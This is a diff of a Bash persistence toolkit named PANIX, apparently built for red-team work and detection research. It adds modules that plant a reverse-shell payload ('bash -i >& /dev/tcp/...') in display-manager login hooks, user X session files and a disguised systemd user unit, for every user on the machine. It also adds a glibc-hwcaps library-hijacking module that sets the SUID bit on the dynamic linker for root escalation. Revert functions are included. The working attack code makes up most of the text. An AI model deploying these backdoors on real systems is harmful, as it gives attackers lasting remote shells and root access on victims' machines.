+		if [[ $need_restart -eq 1 ]]; then
+			echo "[*] Restarting D-Bus..."
+			systemctl restart dbus
+			if [[ $? -eq 0 ]]; then
+				echo "[+] D-Bus restarted successfully."
+			else
+				echo "[-] Failed to restart D-Bus. You may need to restart it manually."
+			fi
+		fi
+	}
+
+	# ================================================================
+	# Revert session bus persistence for a single user
+	# ================================================================
+	revert_session_dbus() {
+		local home_dir="$1"
+		local user_services_dir="${home_dir}/.local/share/dbus-1/services"
+		local wrapper_script="${home_dir}/.local/share/dbus-panix-session.sh"
+		local user_systemd_dir="${home_dir}/.config/systemd/user"
+
+		# Remove PANIX-marked D-Bus shadow service files
+		if [[ -d "$user_services_dir" ]]; then
+			for svc_file in "${user_services_dir}"/*.service; do
+				if [[ -f "$svc_file" ]] && grep -q "# PANIX" "$svc_file" 2>/dev/null; then
+					rm -f "$svc_file"
+					echo "[+] Removed shadow D-Bus service: $svc_file"
+					found=1
+				fi
+			done
+		fi
+
+		# Remove PANIX-marked systemd user unit overrides
+		if [[ -d "$user_systemd_dir" ]]; then
+			for unit_file in "${user_systemd_dir}"/*.service; do
+				if [[ -f "$unit_file" ]] && grep -q "# PANIX" "$unit_file" 2>/dev/null; then
+					rm -f "$unit_file"
+					echo "[+] Removed shadow systemd unit: $unit_file"
+					found=1
+				fi
+			done
+		fi
+
+		# Remove the wrapper script
+		if [[ -f "$wrapper_script" ]] && grep -q "# PANIX" "$wrapper_script" 2>/dev/null; then
+			rm -f "$wrapper_script"
+			echo "[+] Removed wrapper script: $wrapper_script"
+			found=1
+		fi
+	}
 
 	echo "[*] Reverting D-Bus persistence module..."
 
-	# Remove the D-Bus service file.
-	if [[ -f "$service_file" ]]; then
-		echo "[+] Removing D-Bus service file: $service_file..."
-		rm -f "$service_file"
-		echo "[+] D-Bus service file removed."
+	# Always revert system bus artifacts (if root)
+	revert_system_dbus
+
+	# Revert session bus artifacts
+	if check_root; then
+		# As root, clean up for all users
+		for user_home in /home/*; do
+			if [[ -d "$user_home" ]]; then
+				revert_session_dbus "$user_home"
+			fi
+		done
 	else
-		echo "[-] D-Bus service file not found: $service_file"
+		# Non-root: clean up current user only
+		revert_session_dbus "$HOME"
 	fi
 
-	# Remove the payload script.
-	if [[ -f "$payload_script" ]]; then
-		echo "[+] Removing payload script: $payload_script..."
-		rm -f "$payload_script"
-		echo "[+] Payload script removed."
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX D-Bus persistence artifacts found."
 	else
-		echo "[-] Payload script not found: $payload_script"
+		echo "[+] D-Bus persistence reverted."
 	fi
 
-	# Remove the D-Bus configuration file.
-	if [[ -f "$conf_file" ]]; then
-		echo "[+] Removing D-Bus configuration file: $conf_file..."
-		rm -f "$conf_file"
-		echo "[+] D-Bus configuration file removed."
-	else
-		echo "[-] D-Bus configuration file not found: $conf_file"
-	fi
-
-	# Restart D-Bus to apply the changes.
-	echo "[*] Restarting D-Bus..."
-	systemctl restart dbus
-	if [[ $? -eq 0 ]]; then
-		echo "[+] D-Bus restarted successfully."
-	else
-		echo "[-] Failed to restart D-Bus. You may need to restart it manually."
-	fi
-
-	echo "[+] D-Bus persistence reverted."
 	return 0
 }
 
@@ -2276,6 +2935,708 @@ revert_git() {
 	return 0
 }
 
+# Module: setup_graphical_session.sh
+setup_graphical_session() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# X11 / display manager session hook persistence.
+	#
+	# Abuses graphical session startup hooks to execute a payload when
+	# a user logs in via the display manager (GDM, LightDM, SDDM, startx).
+	#
+	# System-wide hooks (root required):
+	#   /etc/X11/Xsession.d/*   — Sourced by Xsession on Debian/Ubuntu/derivatives
+	#   GDM PostLogin/Default    — Executed by GDM after authentication
+	#   LightDM session-setup    — Executed by LightDM before the user session
+	#   SDDM Xsetup             — Executed before the X server session
+	#
+	# User-level hooks (auto-detected, no root required):
+	#   ~/.xsessionrc            — Sourced by Xsession on Debian/Ubuntu (X11 sessions)
+	#   ~/.xprofile              — Sourced by SDDM, some GDM/LightDM setups
+	#
+	# The module auto-detects which display managers AND which user-level
+	# hooks are present. It only deploys user-level hooks that are confirmed
+	# to be sourced by the system's session startup scripts. If no user-level
+	# hooks are detected, the non-root path will error with suggestions.
+
+	usage_graphical_session() {
+		echo "Usage: ./panix.sh --graphical-session [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (as root — deploys to all detected display manager hooks):"
+				echo "sudo ./panix.sh --graphical-session --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (as user — deploys to detected user-level hooks):"
+				echo "./panix.sh --graphical-session --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --graphical-session --custom --payload 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" > /dev/null 2>&1 &'"
+				exit 0
+				;;
+			--help|-h )
+				usage_graphical_session
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --graphical-session: $1"
+				echo "Try './panix.sh --graphical-session --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --graphical-session --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --graphical-session --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --graphical-session --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 ]]; then
+		if [[ -z $payload ]]; then
+			echo "Error: --payload must be specified when using --custom."
+			echo "Try './panix.sh --graphical-session --help' for more information."
+			exit 1
+		fi
+	fi
+
+	local deployed=0
+
+	# ================================================================
+	# Detect session type: X11 vs Wayland
+	# ================================================================
+	# ~/.xsessionrc and ~/.xprofile are ONLY sourced during X11 sessions
+	# (via the /etc/X11/Xsession chain). On Wayland sessions (the default
+	# on modern Ubuntu/Fedora with GDM), these files are never read.
+	# The root-only hooks (GDM PostLogin, Xsession.d) work on both.
+
+	local wayland_default=0
+
+	# Method 1: Check XDG_SESSION_TYPE (set in graphical sessions)
+	if [[ "$XDG_SESSION_TYPE" == "wayland" ]]; then
+		wayland_default=1
+	elif [[ "$XDG_SESSION_TYPE" == "x11" ]]; then
+		wayland_default=0
+	fi
+
+	# Method 2: Use loginctl to check active graphical sessions
+	# More reliable than XDG_SESSION_TYPE when running from SSH/tty
+	if [[ -z "$XDG_SESSION_TYPE" || "$XDG_SESSION_TYPE" == "tty" ]]; then
+		if command -v loginctl &>/dev/null; then
+			local graphical_session_id
+			graphical_session_id=$(loginctl list-sessions --no-legend 2>/dev/null | awk '{print $1}' | while read -r sid; do
+				local stype
+				stype=$(loginctl show-session "$sid" -p Type --value 2>/dev/null)
+				if [[ "$stype" == "wayland" || "$stype" == "x11" ]]; then
+					echo "$sid"
+					break
+				fi
+			done)
+
+			if [[ -n "$graphical_session_id" ]]; then
+				local session_type
+				session_type=$(loginctl show-session "$graphical_session_id" -p Type --value 2>/dev/null)
+				if [[ "$session_type" == "wayland" ]]; then
+					wayland_default=1
+				elif [[ "$session_type" == "x11" ]]; then
+					wayland_default=0
+				fi
+			fi
+		fi
+	fi
+
+	# Method 3: Fall back to GDM config if no active session found
+	if [[ $wayland_default -eq 0 && ( -z "$XDG_SESSION_TYPE" || "$XDG_SESSION_TYPE" == "tty" ) ]]; then
+		for gdm_conf in /etc/gdm3/custom.conf /etc/gdm/custom.conf; do
+			if [[ -f "$gdm_conf" ]]; then
+				if grep -q "^WaylandEnable=false" "$gdm_conf" 2>/dev/null; then
+					wayland_default=0
+				else
+					wayland_default=1
+				fi
+				break
+			fi
+		done
+	fi
+
+	# ================================================================
+	# Detect which user-level session hooks exist in the X11 chain
+	# ================================================================
+	# These are X11-only hooks — they exist on the system but only fire
+	# when the user logs in to an X11 session.
+
+	local user_hook_targets=()
+
+	# Check for ~/.xsessionrc sourcing in Xsession.d
+	# Debian/Ubuntu: /etc/X11/Xsession.d/40x11-common_xsessionrc
+	if grep -rql 'xsessionrc' /etc/X11/Xsession.d/ 2>/dev/null; then
+		user_hook_targets+=(".xsessionrc")
+	fi
+
+	# Check for ~/.xprofile sourcing in display manager session scripts
+	local xprofile_found=0
+	for session_script in \
+		/etc/X11/Xsession \
+		/etc/gdm3/Xsession \
+		/etc/gdm/Xsession \
+		/etc/lightdm/Xsession \
+		/usr/share/sddm/scripts/Xsession \
+		/usr/share/lightdm/lightdm.conf.d/*.conf; do
+		if [[ -f "$session_script" ]] && grep -q 'xprofile' "$session_script" 2>/dev/null; then
+			xprofile_found=1
+			break
+		fi
+	done
+
+	# Also check Xsession.d drop-ins for xprofile references
+	if [[ $xprofile_found -eq 0 ]]; then
+		if grep -rql 'xprofile' /etc/X11/Xsession.d/ 2>/dev/null; then
+			xprofile_found=1
+		fi
+	fi
+
+	if [[ $xprofile_found -eq 1 ]]; then
+		user_hook_targets+=(".xprofile")
+	fi
+
+	if [[ ${#user_hook_targets[@]} -gt 0 ]]; then
+		echo "[*] Detected user-level X11 session hooks: ${user_hook_targets[*]}"
+	else
+		echo "[*] No user-level session hooks (~/.xprofile, ~/.xsessionrc) found in X11 chain."
+	fi
+
+	if [[ $wayland_default -eq 1 ]]; then
+		echo "[!] Wayland session detected — user-level hooks (.xsessionrc/.xprofile) only fire on X11 sessions."
+	fi
+
+	# ================================================================
+	# Helper: deploy payload to a single user-level session hook file
+	# ================================================================
+
+	deploy_user_hook() {
+		local home_dir="$1"
+		local hook_file="$2"
+		local target="${home_dir}/${hook_file}"
+
+		# Skip if already injected
+		if [[ -f "$target" ]] && grep -q "# PANIX" "$target" 2>/dev/null; then
+			echo "[*] Already injected, skipping: $target"
+			return
+		fi
+
+		# Backup existing file if present
+		if [[ -f "$target" ]] && ! grep -q "# PANIX" "$target" 2>/dev/null; then
+			cp "$target" "${target}.bak"
+			echo "[*] Backed up existing ${hook_file} to ${target}.bak"
+		fi
+
+		# Append payload (backgrounded so the session continues normally)
+		printf '\n# PANIX\n%s\n' "$payload" >> "$target"
+		echo "[+] Deployed payload to: $target"
+
+		# Fix ownership when running as root for non-root users
+		if check_root && [[ "$home_dir" != "/root" ]]; then
+			local owner
+			owner=$(stat -c '%U:%G' "$home_dir" 2>/dev/null)
+			if [[ -n "$owner" ]]; then
+				chown "$owner" "$target"
+				if [[ -f "${target}.bak" ]]; then
+					chown "$owner" "${target}.bak"
+				fi
+			fi
+		fi
+
+		deployed=1
+	}
+
+	# Helper: deploy all detected X11 hooks for a single user
+	deploy_user_hooks() {
+		local home_dir="$1"
+		for hook in "${user_hook_targets[@]}"; do
+			deploy_user_hook "$home_dir" "$hook"
+		done
+	}
+
+	# ================================================================
+	# Helper: deploy Wayland-compatible systemd user unit
+	# ================================================================
+	# On Wayland, ~/.xprofile and ~/.xsessionrc are never sourced.
+	# Instead we create a systemd user service that is pulled in by
+	# graphical-session.target — activated by GNOME, KDE, etc. when
+	# the graphical session starts (works on both X11 and Wayland).
+	#
+	# We manually create the WantedBy symlink instead of running
+	# "systemctl --user enable" so this works when deploying as root
+	# for other users.
+
+	deploy_wayland_user_unit() {
+		local home_dir="$1"
+		local unit_dir="${home_dir}/.config/systemd/user"
+		local wants_dir="${unit_dir}/graphical-session.target.wants"
+		local script_path="${home_dir}/.local/bin/panix-graphical-session.sh"
+		local unit_file="${unit_dir}/panix-graphical-session.service"
+		local unit_name="panix-graphical-session.service"
+
+		# Skip if already deployed
+		if [[ -f "$unit_file" ]] && grep -q "# PANIX" "$unit_file" 2>/dev/null; then
+			echo "[*] Wayland user unit already deployed, skipping: $unit_file"
+			return
+		fi
+
+		mkdir -p "$unit_dir" "$wants_dir" "$(dirname "$script_path")"
+
+		# Create the payload script
+		printf '#!/bin/bash\n# PANIX\n%s\n' "$payload" > "$script_path"
+		chmod +x "$script_path"
+		echo "[+] Created payload script: $script_path"
+
+		# Create the systemd user service
+		# Type=oneshot: run once on session start
+		# KillMode=none: don't kill the detached reverse shell when the unit exits
+		cat > "$unit_file" <<-UNIT
+		# PANIX
+		[Unit]
+		Description=Session Services
+		After=graphical-session.target
+
+		[Service]
+		Type=oneshot
+		KillMode=none
+		ExecStart=${script_path}
+
+		[Install]
+		WantedBy=graphical-session.target
+		UNIT
+		echo "[+] Created systemd user unit: $unit_file"
+
+		# Create the WantedBy symlink (equivalent to systemctl --user enable)
+		ln -sf "$unit_file" "${wants_dir}/${unit_name}" 2>/dev/null
+		echo "[+] Enabled unit via symlink: ${wants_dir}/${unit_name}"
+
+		# Fix ownership when running as root for non-root users
+		if check_root && [[ "$home_dir" != "/root" ]]; then
+			local owner
+			owner=$(stat -c '%U:%G' "$home_dir" 2>/dev/null)
+			if [[ -n "$owner" ]]; then
+				chown -R "$owner" "${home_dir}/.config/systemd"
+				chown "$owner" "$script_path"
+				chown "$owner" "$(dirname "$script_path")"
+			fi
+		fi
+
+		deployed=1
+	}
+
+	if check_root; then
+		echo "[*] Running as root — deploying to all detected display manager hooks."
+		echo ""
+
+		# ============================================================
+		# Hook 1: /etc/X11/Xsession.d/ drop-in (Debian/Ubuntu/derivatives)
+		# ============================================================
+		# The Xsession script sources all files in /etc/X11/Xsession.d/
+		# in alphabetical order during graphical login. Files are sourced
+		# (with "."), not executed — no shebang needed.
+		# This is used by GDM, LightDM, and SDDM on Debian-based systems.
+
+		if [[ -d /etc/X11/Xsession.d ]]; then
+			local xsession_script="/etc/X11/Xsession.d/99panix"
+			printf '# PANIX — X session persistence hook\n%s\n' "$payload" > "$xsession_script"
+			chmod 0644 "$xsession_script"
+			echo "[+] Created Xsession.d drop-in: $xsession_script"
+			deployed=1
+		fi
+
+		# ============================================================
+		# Hook 2: GDM PostLogin script
+		# ============================================================
+		# GDM runs executable scripts in its PostLogin directory after
+		# successful authentication. The "Default" script runs for all
+		# users. Works with both X11 and Wayland sessions.
+		#   Debian/Ubuntu: /etc/gdm3/PostLogin/
+		#   RHEL/Fedora:   /etc/gdm/PostLogin/
+
+		local gdm_postlogin_dir=""
+		if [[ -d /etc/gdm3/PostLogin ]]; then
+			gdm_postlogin_dir="/etc/gdm3/PostLogin"
+		elif [[ -d /etc/gdm/PostLogin ]]; then
+			gdm_postlogin_dir="/etc/gdm/PostLogin"
+		elif [[ -d /etc/gdm3 ]]; then
+			mkdir -p /etc/gdm3/PostLogin
+			gdm_postlogin_dir="/etc/gdm3/PostLogin"
+		elif [[ -d /etc/gdm ]]; then
+			mkdir -p /etc/gdm/PostLogin
+			gdm_postlogin_dir="/etc/gdm/PostLogin"
+		fi
+
+		if [[ -n "$gdm_postlogin_dir" ]]; then
+			local gdm_script="${gdm_postlogin_dir}/Default"
+
+			if [[ -f "$gdm_script" ]] && ! grep -q "# PANIX" "$gdm_script" 2>/dev/null; then
+				# Existing Default script — backup and inject
+				cp "$gdm_script" "${gdm_script}.bak"
+				printf '\n# PANIX\n%s\n' "$payload" >> "$gdm_script"
+				echo "[+] Injected into existing GDM PostLogin script: $gdm_script"
+			elif [[ -f "$gdm_script" ]] && grep -q "# PANIX" "$gdm_script" 2>/dev/null; then
+				echo "[*] GDM PostLogin already contains PANIX payload, skipping."
+			else
+				# Create new Default script
+				printf '#!/bin/bash\n# PANIX\n%s\n' "$payload" > "$gdm_script"
+				chmod +x "$gdm_script"
+				echo "[+] Created GDM PostLogin script: $gdm_script"
+			fi
+			deployed=1
+		fi
+
+		# ============================================================
+		# Hook 3: LightDM session-setup-script
+		# ============================================================
+		# LightDM's session-setup-script directive runs a script as root
+		# before the user session starts. We use a drop-in config in
+		# /etc/lightdm/lightdm.conf.d/ to avoid modifying the main config.
+
+		if [[ -d /etc/lightdm ]]; then
+			local lightdm_conf_dir="/etc/lightdm/lightdm.conf.d"
+			local lightdm_script="/usr/local/bin/panix-graphical-session.sh"
+
+			mkdir -p "$lightdm_conf_dir"
+
+			# Create the payload script
+			printf '#!/bin/bash\n# PANIX\n%s\n' "$payload" > "$lightdm_script"
+			chmod +x "$lightdm_script"
+
+			# Create the drop-in config pointing to our script
+			printf '# PANIX\n[Seat:*]\nsession-setup-script=%s\n' "$lightdm_script" > "${lightdm_conf_dir}/99-panix.conf"
+
+			echo "[+] Created LightDM session-setup-script: $lightdm_script"
+			echo "[+] Created LightDM drop-in config: ${lightdm_conf_dir}/99-panix.conf"
+			deployed=1
+		fi
+
+		# ============================================================
+		# Hook 4: SDDM Xsetup script
+		# ============================================================
+		# SDDM (KDE's display manager) runs /usr/share/sddm/scripts/Xsetup
+		# before the X server session starts. We inject into it if found.
+
+		local sddm_xsetup="/usr/share/sddm/scripts/Xsetup"
+		if [[ -f "$sddm_xsetup" ]]; then
+			if ! grep -q "# PANIX" "$sddm_xsetup" 2>/dev/null; then
+				cp "$sddm_xsetup" "${sddm_xsetup}.bak"
+				printf '\n# PANIX\n%s\n' "$payload" >> "$sddm_xsetup"
+				echo "[+] Injected into SDDM Xsetup: $sddm_xsetup"
+			else
+				echo "[*] SDDM Xsetup already contains PANIX payload, skipping."
+			fi
+			deployed=1
+		fi
+
+		# ============================================================
+		# Hook 5: Deploy user-level hooks for all users
+		# ============================================================
+
+		echo ""
+		if [[ $wayland_default -eq 1 ]]; then
+			echo "[*] Deploying Wayland-compatible user-level hooks (systemd user unit)..."
+			for user_home in /home/*; do
+				if [[ -d "$user_home" ]]; then
+					deploy_wayland_user_unit "$user_home"
+				fi
+			done
+		elif [[ ${#user_hook_targets[@]} -gt 0 ]]; then
+			echo "[*] Deploying X11 user-level hooks (${user_hook_targets[*]})..."
+			for user_home in /home/*; do
+				if [[ -d "$user_home" ]]; then
+					deploy_user_hooks "$user_home"
+				fi
+			done
+		fi
+
+	else
+		# ============================================================
+		# Non-root: deploy to user-level hooks
+		# ============================================================
+
+		if [[ $wayland_default -eq 1 ]]; then
+			echo "[*] Running as non-root (Wayland) — deploying systemd user unit."
+			echo ""
+			deploy_wayland_user_unit "$HOME"
+		elif [[ ${#user_hook_targets[@]} -gt 0 ]]; then
+			echo "[*] Running as non-root (X11) — deploying to user-level hooks."
+			echo ""
+			deploy_user_hooks "$HOME"
+		else
+			echo "[-] No user-level session hooks detected on this system."
+			echo "    Neither Wayland nor X11 hooks could be determined."
+			echo "    Consider using --xdg (XDG autostart) or --dbus --session instead."
+			exit 1
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	if [[ $deployed -eq 0 ]]; then
+		echo "[-] Warning: No display manager hooks were found or deployed."
+		echo "    Ensure a graphical desktop environment is installed."
+	else
+		echo "[+] X session persistence established!"
+		echo "[*] Persistence triggers on the next graphical login."
+		if check_root; then
+			echo "[*] System-wide hooks (GDM PostLogin, Xsession.d) fire for ALL users."
+		fi
+		if [[ $wayland_default -eq 1 ]]; then
+			echo "[*] Wayland session — using systemd user unit (graphical-session.target)."
+		fi
+	fi
+}
+
+# Revert Module: revert_graphical_session.sh
+revert_graphical_session() {
+	usage_revert_graphical_session() {
+		echo "Usage: ./panix.sh --revert graphical-session"
+		echo "Reverts any changes made by the setup_graphical_session module."
+	}
+
+	local found=0
+
+	# ================================================================
+	# Helper: revert a single user-level session hook file
+	# ================================================================
+
+	revert_user_hook() {
+		local target="$1"
+
+		if [[ -f "$target" ]] && grep -q "# PANIX" "$target" 2>/dev/null; then
+			if [[ -f "${target}.bak" ]]; then
+				# Restore from backup
+				mv "${target}.bak" "$target"
+				echo "[+] Restored from backup: $target"
+			else
+				# Remove the PANIX marker and the line after it (the payload)
+				sed -i '/# PANIX/{N;d;}' "$target"
+
+				# Remove any empty trailing lines
+				sed -i -e :a -e '/^\n*$/{$d;N;ba' -e '}' "$target" 2>/dev/null
+
+				# If file is now empty, remove it
+				if [[ ! -s "$target" ]]; then
+					rm -f "$target"
+					echo "[+] Removed empty file: $target"
+				else
+					echo "[+] Removed PANIX lines from: $target"
+				fi
+			fi
+			found=1
+		fi
+	}
+
+	# ================================================================
+	# Helper: revert Wayland systemd user unit for a single user
+	# ================================================================
+
+	revert_wayland_user_unit() {
+		local home_dir="$1"
+		local unit_dir="${home_dir}/.config/systemd/user"
+		local wants_dir="${unit_dir}/graphical-session.target.wants"
+		local unit_file="${unit_dir}/panix-graphical-session.service"
+		local script_path="${home_dir}/.local/bin/panix-graphical-session.sh"
+
+		# Remove the WantedBy symlink
+		if [[ -L "${wants_dir}/panix-graphical-session.service" ]]; then
+			rm -f "${wants_dir}/panix-graphical-session.service"
+			echo "[+] Removed symlink: ${wants_dir}/panix-graphical-session.service"
+			found=1
+		fi
+
+		# Remove the unit file
+		if [[ -f "$unit_file" ]] && grep -q "# PANIX" "$unit_file" 2>/dev/null; then
+			rm -f "$unit_file"
+			echo "[+] Removed systemd user unit: $unit_file"
+			found=1
+		fi
+
+		# Remove the payload script
+		if [[ -f "$script_path" ]] && grep -q "# PANIX" "$script_path" 2>/dev/null; then
+			rm -f "$script_path"
+			echo "[+] Removed payload script: $script_path"
+			found=1
+
+			# Clean up empty .local/bin/ directory
+			if [[ -d "$(dirname "$script_path")" ]] && [[ -z "$(ls -A "$(dirname "$script_path")" 2>/dev/null)" ]]; then
+				rmdir "$(dirname "$script_path")" 2>/dev/null
+			fi
+		fi
+
+		# Clean up empty wants directory
+		if [[ -d "$wants_dir" ]] && [[ -z "$(ls -A "$wants_dir" 2>/dev/null)" ]]; then
+			rmdir "$wants_dir" 2>/dev/null
+		fi
+	}
+
+	# Helper: revert all user-level hooks for a single user
+	revert_user_all() {
+		local home_dir="$1"
+		# X11 hooks
+		revert_user_hook "${home_dir}/.xprofile"
+		revert_user_hook "${home_dir}/.xsessionrc"
+		# Wayland hook
+		revert_wayland_user_unit "$home_dir"
+	}
+
+	# ================================================================
+	# Step 1: Remove /etc/X11/Xsession.d/ drop-in
+	# ================================================================
+
+	if [[ -f /etc/X11/Xsession.d/99panix ]]; then
+		rm -f /etc/X11/Xsession.d/99panix
+		echo "[+] Removed Xsession.d drop-in: /etc/X11/Xsession.d/99panix"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 2: Revert GDM PostLogin script
+	# ================================================================
+
+	local gdm_postlogin_dirs=(
+		"/etc/gdm3/PostLogin"
+		"/etc/gdm/PostLogin"
+	)
+
+	for gdm_dir in "${gdm_postlogin_dirs[@]}"; do
+		local gdm_script="${gdm_dir}/Default"
+		if [[ -f "$gdm_script" ]] && grep -q "# PANIX" "$gdm_script" 2>/dev/null; then
+			if [[ -f "${gdm_script}.bak" ]]; then
+				# Restore from backup (we injected into an existing script)
+				mv "${gdm_script}.bak" "$gdm_script"
+				echo "[+] Restored GDM PostLogin from backup: $gdm_script"
+			else
+				# We created this script — remove it entirely
+				rm -f "$gdm_script"
+				echo "[+] Removed GDM PostLogin script: $gdm_script"
+			fi
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 3: Remove LightDM drop-in config and script
+	# ================================================================
+
+	local lightdm_conf="/etc/lightdm/lightdm.conf.d/99-panix.conf"
+	local lightdm_script="/usr/local/bin/panix-graphical-session.sh"
+
+	if [[ -f "$lightdm_conf" ]] && grep -q "# PANIX" "$lightdm_conf" 2>/dev/null; then
+		rm -f "$lightdm_conf"
+		echo "[+] Removed LightDM drop-in config: $lightdm_conf"
+		found=1
+	fi
+
+	if [[ -f "$lightdm_script" ]] && grep -q "# PANIX" "$lightdm_script" 2>/dev/null; then
+		rm -f "$lightdm_script"
+		echo "[+] Removed LightDM session-setup-script: $lightdm_script"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 4: Revert SDDM Xsetup script
+	# ================================================================
+
+	local sddm_xsetup="/usr/share/sddm/scripts/Xsetup"
+	if [[ -f "$sddm_xsetup" ]] && grep -q "# PANIX" "$sddm_xsetup" 2>/dev/null; then
+		if [[ -f "${sddm_xsetup}.bak" ]]; then
+			mv "${sddm_xsetup}.bak" "$sddm_xsetup"
+			echo "[+] Restored SDDM Xsetup from backup: $sddm_xsetup"
+		else
+			sed -i '/# PANIX/{N;d;}' "$sddm_xsetup"
+			echo "[+] Removed PANIX lines from SDDM Xsetup: $sddm_xsetup"
+		fi
+		found=1
+	fi
+
+	# ================================================================
+	# Step 5: Revert user-level hooks for all users
+	# ================================================================
+	# We always check X11 hooks (.xprofile, .xsessionrc) AND the
+	# Wayland systemd user unit, regardless of current session type,
+	# because the system may have changed since the artifacts were deployed.
+
+	if check_root; then
+		for user_home in /home/*; do
+			if [[ -d "$user_home" ]]; then
+				revert_user_all "$user_home"
+			fi
+		done
+		# Also check root's home
+		revert_user_all "/root"
+	else
+		revert_user_all "$HOME"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX X session persistence artifacts found."
+	else
+		echo "[+] X session persistence reverted."
+	fi
+
+	return 0
+}
+
 # Module: setup_grub.sh
 setup_grub() {
 	local default=0
@@ -2521,6 +3882,502 @@ revert_grub() {
 	echo "[+] GRUB configuration updated."
 
 	echo "[+] GRUB persistence reverted successfully."
+	return 0
+}
+
+# Module: setup_hwcaps.sh
+setup_hwcaps() {
+	local default=0
+	local target_lib=""
+
+	# glibc-hwcaps shared library hijacking persistence.
+	#
+	# Abuses glibc's hardware capabilities directory mechanism (glibc ≥ 2.33)
+	# to shadow a legitimate shared library. The dynamic linker (ld.so) checks
+	# <lib_dir>/glibc-hwcaps/<level>/ BEFORE the standard library path. By
+	# placing a modified copy of a real library in the hwcaps directory, we can
+	# inject a constructor that fires whenever ANY process loads that library.
+	#
+	# The constructor sets the SUID bit on the dynamic linker (ld-linux-*.so.2).
+	# This is:
+	#   - Safe: no fork(), no exec(), no network — just stat() + chmod()
+	#   - Idempotent: SUID already set? Return immediately (NOP, one stat() call)
+	#   - Self-healing: remove the SUID bit and the next root process restores it
+	#   - Stealthy: no new files, no file copies, no config changes
+	#
+	# Privilege escalation: /path/to/ld-linux-x86-64.so.2 /bin/bash -p
+	#
+	# Root only: requires writing to system library paths.
+	#
+	# Ref: man ld.so (glibc-hwcaps), glibc commit "Add glibc-hwcaps support"
+
+	usage_hwcaps() {
+		echo "Usage: ./panix.sh --hwcaps [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Set SUID on dynamic linker (safe, self-healing)"
+		echo "  --lib <library>                    Target library to shadow (optional, auto-detected)"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--lib )
+				shift
+				target_lib="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --hwcaps --default"
+				echo ""
+				echo "--default (specific library):"
+				echo "sudo ./panix.sh --hwcaps --default --lib libpcre2-8.so.0"
+				exit 0
+				;;
+			--help|-h )
+				usage_hwcaps
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --hwcaps: $1"
+				echo "Try './panix.sh --hwcaps --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Root check
+	if ! check_root; then
+		echo "Error: This technique requires root privileges."
+		exit 1
+	fi
+
+	# Validate arguments
+	if [[ $default -eq 0 ]]; then
+		echo "Error: --default must be specified."
+		echo "Try './panix.sh --hwcaps --help' for more information."
+		exit 1
+	fi
+
+	# Check gcc
+	local compiler=""
+	for cc in gcc cc; do
+		if command -v "$cc" &>/dev/null; then
+			compiler="$cc"
+			break
+		fi
+	done
+
+	if [[ -z "$compiler" ]]; then
+		echo "Error: No C compiler found (gcc, cc)."
+		echo "Install with: apt install gcc (Debian/Ubuntu) or yum install gcc (RHEL/CentOS)"
+		exit 1
+	fi
+
+	# Check patchelf
+	if ! command -v patchelf &>/dev/null; then
+		echo "Error: patchelf is required but not installed."
+		echo "Install with: apt install patchelf (Debian/Ubuntu) or yum install patchelf (RHEL/CentOS)"
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Detect the dynamic linker path
+	# ================================================================
+	# The ELF interpreter is embedded in every ELF binary. We extract it
+	# from /bin/sh to get the exact path for this system.
+
+	local ld_path=""
+	if command -v readelf &>/dev/null; then
+		ld_path=$(readelf -l /bin/sh 2>/dev/null | grep "interpreter:" | sed 's/.*\[//;s/\]//')
+	fi
+
+	# Fallback: check common paths
+	if [[ -z "$ld_path" || ! -f "$ld_path" ]]; then
+		for candidate in /lib64/ld-linux-x86-64.so.2 /lib/ld-linux-x86-64.so.2 /lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 /lib/ld-linux-aarch64.so.1; do
+			if [[ -f "$candidate" ]]; then
+				ld_path="$candidate"
+				break
+			fi
+		done
+	fi
+
+	if [[ -z "$ld_path" || ! -f "$ld_path" ]]; then
+		echo "[-] Error: Could not locate the dynamic linker (ld-linux-*.so.2)."
+		exit 1
+	fi
+
+	# Resolve symlink to get the actual file
